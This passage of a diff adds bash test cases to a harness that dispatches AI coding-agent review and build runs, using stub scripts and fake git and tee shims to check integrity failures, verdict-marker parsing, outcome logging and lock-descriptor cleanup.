+s1 quote untracked content check" >/dev/null 2>"$TMP/s1-quote.err" || s1_quote_rc=$?
+if [ "$s1_quote_rc" -eq 1 ] && grep -qF "FAIL: plan lane post-run integrity" "$TMP/s1-quote.err" \
+    && ! awk -F'\t' -v t="t-s1-quote" '$3==t && $5=="ok" {found=1} END {exit !found}' "$TMP/state/review-outcomes.tsv" 2>/dev/null \
+    && [ "$(cur "$SVC")" = "main" ]; then
+  echo "ok: s1-quote-untracked-modified-fails-integrity-no-outcome"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s1-quote rc=$s1_quote_rc branch=[$(cur "$SVC")] stderr:"; cat "$TMP/s1-quote.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" stash drop >/dev/null 2>&1 || true
+rm -f "$SVC/quote\"x.txt"
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D opencode/t-s1-quote >/dev/null 2>&1 || true
+
+# w8-linkdir: untracked dir holding a symlink; stub retargets the link
+# (regular files untouched) -> LINK line changes -> FAIL rc 1, no outcome.
+cat >"$TMP/stub-linkdir.sh" <<'EOF'
+#!/usr/bin/env bash
+ln -sfn target-b.txt linkdir/link.txt
+exit 0
+EOF
+chmod +x "$TMP/stub-linkdir.sh"
+cat >"$TMP/fakebin-w8/git" <<FAKEGIT
+#!/usr/bin/env bash
+case "\$*" in
+  *"checkout -b opencode/t-s1-linkdir"*)
+    mkdir -p "$SVC/linkdir"
+    printf 'orig-a\n' >"$SVC/linkdir/target-a.txt"
+    printf 'orig-b\n' >"$SVC/linkdir/target-b.txt"
+    ln -sfn target-a.txt "$SVC/linkdir/link.txt"
+    ;;
+esac
+exec "$REAL_GIT" "\$@"
+FAKEGIT
+chmod +x "$TMP/fakebin-w8/git"
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D opencode/t-s1-linkdir >/dev/null 2>&1 || true
+rm -rf "$SVC/linkdir"
+s1_linkdir_rc=0
+PATH="$TMP/fakebin-w8:$PATH" OPENCODE_EXEC_TICKET_BIN="$TMP/ticket-stub.sh" OPENCODE_BIN="$TMP/stub-linkdir.sh" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+    bash "$EXEC" --lane review --ticket t-s1-linkdir --dir "$SVC" --task-class review -- "Scope: svc-a file.txt
+s1 linkdir untracked symlink check" >/dev/null 2>"$TMP/s1-linkdir.err" || s1_linkdir_rc=$?
+if [ "$s1_linkdir_rc" -eq 1 ] && grep -qF "FAIL: plan lane post-run integrity" "$TMP/s1-linkdir.err" \
+    && ! awk -F'\t' -v t="t-s1-linkdir" '$3==t && $5=="ok" {found=1} END {exit !found}' "$TMP/state/review-outcomes.tsv" 2>/dev/null \
+    && [ "$(cur "$SVC")" = "main" ]; then
+  echo "ok: s1-linkdir-symlink-retarget-fails-integrity-no-outcome"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s1-linkdir rc=$s1_linkdir_rc branch=[$(cur "$SVC")] stderr:"; cat "$TMP/s1-linkdir.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" stash drop >/dev/null 2>&1 || true
+rm -rf "$SVC/linkdir"
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D opencode/t-s1-linkdir >/dev/null 2>&1 || true
+
+# (x) S2 verdict marker + per-run outcomes: approved marker -> ok row
+# rc0; rejected marker -> rejected row rc0 + WARN + prgate lookup
+# refuses; no marker -> rc1 no row (missing); marker mid-output -> rc1
+# (malformed); head mismatch -> rc1 (mismatch); trailing blank lines
+# after marker still pass (last NON-EMPTY line); build lane needs no
+# marker rc0 and writes no capture. All lanes write dispatch-outcomes.
+cat >"$TMP/stub-s2-approved.sh" <<'EOF'
+#!/usr/bin/env bash
+printf 'review findings text\n'
+printf 'SABO_RESULT status=approved head=%s\n' "$(git rev-parse HEAD)"
+exit 0
+EOF
+cat >"$TMP/stub-s2-rejected.sh" <<'EOF'
+#!/usr/bin/env bash
+printf 'review findings text\n'
+printf 'SABO_RESULT status=rejected head=%s\n' "$(git rev-parse HEAD)"
+exit 0
+EOF
+cat >"$TMP/stub-s2-nomarker.sh" <<'EOF'
+#!/usr/bin/env bash
+printf 'review findings text\n'
+exit 0
+EOF
+cat >"$TMP/stub-s2-mid.sh" <<'EOF'
+#!/usr/bin/env bash
+printf 'SABO_RESULT status=approved head=%s\n' "$(git rev-parse HEAD)"
+printf 'extra line after marker\n'
+exit 0
+EOF
+cat >"$TMP/stub-s2-mismatch.sh" <<'EOF'
+#!/usr/bin/env bash
+printf 'SABO_RESULT status=approved head=0000000000000000000000000000000000000000\n'
+exit 0
+EOF
+cat >"$TMP/stub-s2-blank.sh" <<'EOF'
+#!/usr/bin/env bash
+printf 'SABO_RESULT status=approved head=%s\n\n\n' "$(git rev-parse HEAD)"
+exit 0
+EOF
+cat >"$TMP/stub-s2-crlf.sh" <<'EOF'
+#!/usr/bin/env bash
+printf 'SABO_RESULT status=approved head=%s\r\n\r\n' "$(git rev-parse HEAD)"
+exit 0
+EOF
+chmod +x "$TMP/stub-s2-approved.sh" "$TMP/stub-s2-rejected.sh" "$TMP/stub-s2-nomarker.sh" "$TMP/stub-s2-mid.sh" "$TMP/stub-s2-mismatch.sh" "$TMP/stub-s2-blank.sh" "$TMP/stub-s2-crlf.sh"
+s2_run() { # <stub> <ticket>: sets s2_rc (review dispatch)
+  local _stub="$1" _t="$2"
+  git -C "$SVC" checkout -q main 2>/dev/null || true
+  git -C "$SVC" branch -D "opencode/$_t" >/dev/null 2>&1 || true
+  s2_rc=0
+  OPENCODE_BIN="$TMP/$_stub" OPENCODE_AUTH_FILE="$TMP/auth.json" \
+      bash "$EXEC" --lane review --ticket "$_t" --dir "$SVC" --task-class review -- "Scope: svc-a file.txt
+s2 marker check $_t" >/dev/null 2>"$TMP/$_t.err" || s2_rc=$?
+  git -C "$SVC" checkout -q main 2>/dev/null || true
+}
+s2_outcome() { awk -F'\t' -v t="$1" '$3==t {print $5}' "$TMP/state/review-outcomes.tsv" 2>/dev/null || true; }
+s2_drc() { awk -F'\t' -v t="$1" '$3==t {print $6}' "$TMP/state/dispatch-outcomes.tsv" 2>/dev/null || true; }
+# approved -> ok row rc0 (+ capture 0600, dispatch outcome rc0)
+s2_run stub-s2-approved.sh t-s2-approved
+if [ "$s2_rc" -eq 0 ] && [ "$(s2_outcome t-s2-approved)" = "ok" ] && [ "$(s2_drc t-s2-approved)" = "0" ]; then
+  echo "ok: s2-approved-ok-row-rc0"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-approved rc=$s2_rc outcome=[$(s2_outcome t-s2-approved)] drc=[$(s2_drc t-s2-approved)] stderr:"; cat "$TMP/t-s2-approved.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+if [ -f "$TMP/state/t-s2-approved/review-output.txt" ] && [ "$(stat -c '%a' "$TMP/state/t-s2-approved/review-output.txt" 2>/dev/null || true)" = "600" ] \
+    && grep -qF 'SABO_RESULT status=approved head=' "$TMP/state/t-s2-approved/review-output.txt"; then
+  echo "ok: s2-approved-capture-0600-marker"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2 capture missing/wrong-mode:"; ls -l "$TMP/state/t-s2-approved/review-output.txt" 2>/dev/null || true; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+# approved lookup through prgate returns the model (ok row accepted).
+# shellcheck disable=SC1091
+. "$HERE/pr-gate.sh"
+_fixture_head="$(git -C "$SVC" rev-parse HEAD)"
+if [ "$(prgate_review_outcome "$TMP/state" t-s2-approved "$_fixture_head" 2>/dev/null || true)" = "opencode-go/glm-5.3-flash" ]; then
+  echo "ok: s2-approved-prgate-lookup-model"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-approved prgate lookup refused"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" branch -D opencode/t-s2-approved >/dev/null 2>&1 || true
+# rejected -> rejected row rc0 + WARN; prgate lookup refuses (no ok row)
+s2_run stub-s2-rejected.sh t-s2-rejected
+if [ "$s2_rc" -eq 0 ] && [ "$(s2_outcome t-s2-rejected)" = "rejected" ] \
+    && grep -qF "WARN" "$TMP/t-s2-rejected.err" && grep -qF "verdict rejected" "$TMP/t-s2-rejected.err"; then
+  echo "ok: s2-rejected-row-rc0-warn"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-rejected rc=$s2_rc outcome=[$(s2_outcome t-s2-rejected)] stderr:"; cat "$TMP/t-s2-rejected.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+if prgate_review_outcome "$TMP/state" t-s2-rejected "$_fixture_head" >/dev/null 2>&1; then
+  echo "NOT OK: s2-rejected prgate lookup accepted"; FAIL_COUNT=$((FAIL_COUNT+1))
+else
+  echo "ok: s2-rejected-prgate-refuses"; PASS=$((PASS+1))
+fi
+git -C "$SVC" branch -D opencode/t-s2-rejected >/dev/null 2>&1 || true
+# no marker -> rc1, no row, FAIL missing, dispatch outcome rc1
+s2_run stub-s2-nomarker.sh t-s2-nomarker
+if [ "$s2_rc" -eq 1 ] && [ -z "$(s2_outcome t-s2-nomarker)" ] && [ "$(s2_drc t-s2-nomarker)" = "1" ] \
+    && grep -qF "FAIL: review verdict marker missing" "$TMP/t-s2-nomarker.err" \
+    && ! grep -qF "review findings text" "$TMP/t-s2-nomarker.err"; then
+  echo "ok: s2-no-marker-rc1-no-row-missing"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-nomarker rc=$s2_rc outcome=[$(s2_outcome t-s2-nomarker)] drc=[$(s2_drc t-s2-nomarker)] stderr:"; cat "$TMP/t-s2-nomarker.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" branch -D opencode/t-s2-nomarker >/dev/null 2>&1 || true
+# marker mid-output (extra line after) -> rc1, no row, malformed
+s2_run stub-s2-mid.sh t-s2-mid
+if [ "$s2_rc" -eq 1 ] && [ -z "$(s2_outcome t-s2-mid)" ] \
+    && grep -qF "FAIL: review verdict marker malformed" "$TMP/t-s2-mid.err"; then
+  echo "ok: s2-mid-marker-rc1-malformed"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-mid rc=$s2_rc outcome=[$(s2_outcome t-s2-mid)] stderr:"; cat "$TMP/t-s2-mid.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" branch -D opencode/t-s2-mid >/dev/null 2>&1 || true
+# head mismatch -> rc1, no row, mismatch
+s2_run stub-s2-mismatch.sh t-s2-mismatch
+if [ "$s2_rc" -eq 1 ] && [ -z "$(s2_outcome t-s2-mismatch)" ] \
+    && grep -qF "FAIL: review verdict marker mismatch" "$TMP/t-s2-mismatch.err"; then
+  echo "ok: s2-head-mismatch-rc1"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-mismatch rc=$s2_rc outcome=[$(s2_outcome t-s2-mismatch)] stderr:"; cat "$TMP/t-s2-mismatch.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" branch -D opencode/t-s2-mismatch >/dev/null 2>&1 || true
+# trailing blank lines after marker -> still last non-empty line, ok
+s2_run stub-s2-blank.sh t-s2-blank
+if [ "$s2_rc" -eq 0 ] && [ "$(s2_outcome t-s2-blank)" = "ok" ]; then
+  echo "ok: s2-marker-trailing-blanks-ok"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-blank rc=$s2_rc outcome=[$(s2_outcome t-s2-blank)] stderr:"; cat "$TMP/t-s2-blank.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" branch -D opencode/t-s2-blank >/dev/null 2>&1 || true
+# CRLF marker + blank CRLF line: CR stripped before the NF test, so the
+# marker is still the last non-empty line -> approved ok.
+s2_run stub-s2-crlf.sh t-s2-crlf
+if [ "$s2_rc" -eq 0 ] && [ "$(s2_outcome t-s2-crlf)" = "ok" ]; then
+  echo "ok: s2-marker-crlf-blank-line-ok"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-crlf rc=$s2_rc outcome=[$(s2_outcome t-s2-crlf)] stderr:"; cat "$TMP/t-s2-crlf.err"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" branch -D opencode/t-s2-crlf >/dev/null 2>&1 || true
+# Capture pipeline closes lock FDs for BOTH stages: PATH-shimmed tee and
+# stub opencode each record /proc/self/fd symlink targets; neither may
+# point at a local-slot/repo lockfile (orphaned tee must not wedge locks).
+cat >"$TMP/stub-s2-fdprobe.sh" <<'EOF'
+#!/usr/bin/env bash
+for _ofd in /proc/self/fd/*; do printf '%s\n' "$(readlink "$_ofd" 2>/dev/null || true)" >>"${OPENCODE_FD_LOG:?missing OPENCODE_FD_LOG}"; done
+printf 'SABO_RESULT status=approved head=%s\n' "$(git rev-parse HEAD)"
+exit 0
+EOF
+mkdir -p "$TMP/fakebin-tee"
+cat >"$TMP/fakebin-tee/tee" <<'EOF'
+#!/usr/bin/env bash
+for _tfd in /proc/self/fd/*; do printf '%s\n' "$(readlink "$_tfd" 2>/dev/null || true)" >>"${TEE_FD_LOG:?missing TEE_FD_LOG}"; done
+exec "${REAL_TEE:?missing REAL_TEE}" "$@"
+EOF
+chmod +x "$TMP/stub-s2-fdprobe.sh" "$TMP/fakebin-tee/tee"
+: >"$TMP/opencode-fd.log"; : >"$TMP/tee-fd.log"
+_open_path="$PATH"
+REAL_TEE="$(command -v tee)"; export PATH="$TMP/fakebin-tee:$PATH" TEE_FD_LOG="$TMP/tee-fd.log" OPENCODE_FD_LOG="$TMP/opencode-fd.log" REAL_TEE
+s2_run stub-s2-fdprobe.sh t-s2-fdprobe
+export PATH="$_open_path"; unset TEE_FD_LOG OPENCODE_FD_LOG REAL_TEE
+if [ "$s2_rc" -eq 0 ] && [ "$(s2_outcome t-s2-fdprobe)" = "ok" ] \
+    && [ -s "$TMP/opencode-fd.log" ] && [ -s "$TMP/tee-fd.log" ] \
+    && ! grep -qE 'local-slot-[^/]*\.lock|repo-[^/]*\.lock' "$TMP/opencode-fd.log" \
+    && ! grep -qE 'local-slot-[^/]*\.lock|repo-[^/]*\.lock' "$TMP/tee-fd.log"; then
+  echo "ok: s2-capture-lock-fds-closed-both-stages"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-fdprobe rc=$s2_rc outcome=[$(s2_outcome t-s2-fdprobe)] opencode-fd:"; cat "$TMP/opencode-fd.log" 2>/dev/null; echo "tee-fd:"; cat "$TMP/tee-fd.log" 2>/dev/null; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+git -C "$SVC" branch -D opencode/t-s2-fdprobe >/dev/null 2>&1 || true
+# build lane needs no marker: rc0, no capture file, dispatch outcome rc0
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D opencode/t-s2-build >/dev/null 2>&1 || true
+: >"$STUB_LOG"
+run_exec "s2-build-no-marker" --lane build --ticket t-s2-build --dir "$SVC" --task-class build -- "build s2 check"
+if [ "$(s2_drc t-s2-build)" = "0" ] && [ ! -e "$TMP/state/t-s2-build/review-output.txt" ]; then
+  echo "ok: s2-build-no-marker-outcome-rc0-no-capture"; PASS=$((PASS+1))
+else
+  echo "NOT OK: s2-build drc=[$(s2_drc t-s2-build)] capture-exists=$([ -e "$TMP/state/t-s2-build/review-output.txt" ] && echo yes || echo no)"; FAIL_COUNT=$((FAIL_COUNT+1))
+fi
+_hdr="$(head -n 1 "$TMP/state/dispatch-outcomes.tsv" 2>/dev/null || true)"
+[ "$_hdr" = "$(printf 'ts_epoch\tts_iso\tticket\tlane\trepo\trc\thead_sha')" ] \
+  || { echo "NOT OK: dispatch-outcomes header wrong [$_hdr]"; FAIL_COUNT=$((FAIL_COUNT+1)); }
+echo "ok: s2-dispatch-outcomes-header"; PASS=$((PASS+1))
+_row="$(awk -F'\t' -v t="t-s2-build" '$3==t {print}' "$TMP/state/dispatch-outcomes.tsv" 2>/dev/null || true)"
+case "$_row" in
+  *$'\t'build$'\t'svc-a$'\t'0$'\t'[0-9a-f]*) echo "ok: s2-build-outcome-row-shape"; PASS=$((PASS+1)) ;;
+  *) echo "NOT OK: s2-build outcome row wrong [$_row]"; FAIL_COUNT=$((FAIL_COUNT+1)) ;;
+esac
+git -C "$SVC" checkout -q main 2>/dev/null || true
+git -C "$SVC" branch -D opencode/t-s2-build >/dev/null 2>&1 || true
 
 echo "---"
 echo "passed: $PASS, failed expectations: $FAIL_COUNT"
